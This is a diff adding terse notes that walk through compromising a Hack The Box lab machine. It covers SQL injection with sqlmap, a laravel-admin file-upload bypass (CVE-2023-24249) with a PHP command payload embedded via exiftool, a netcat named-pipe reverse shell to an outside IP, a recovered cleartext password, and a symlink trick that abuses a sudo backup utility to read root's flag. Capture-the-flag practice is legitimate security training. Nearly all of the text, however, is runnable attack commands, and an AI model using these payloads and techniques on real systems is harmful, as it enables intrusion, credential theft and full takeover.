@@ -1,0 +1,20 @@
+usage.htb, admin.usage.htb
+admin: /robots.txt /uploads
+$ sqlmap -r request.txt --level 5 --risk 3 -p email --batch
+admin:whatever1
+--> laravel-admin - v1.8.19, CVE-2023-24249
+http://admin.usage.htb/admin/auth/setting
+
+change file: shell.img
+$ exiftool -Comment="<?php system(\"ping -c 3 10.10.14.28\");?>" payload.png
+burp, Repeater: "shell.png" --> "shell.img.png"
+
+php# rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.51 4554 >/tmp/f
+
+dash$ cat .monitrc
+xander:3nc0d3d_pa$$w0rd
+
+cd /var/www/html/
+touch '@root.txt'
+ln -s -r /root/root.txt root.txt
+sudo /usr/bin/usage_management #Opcion 1 (Project Backup)
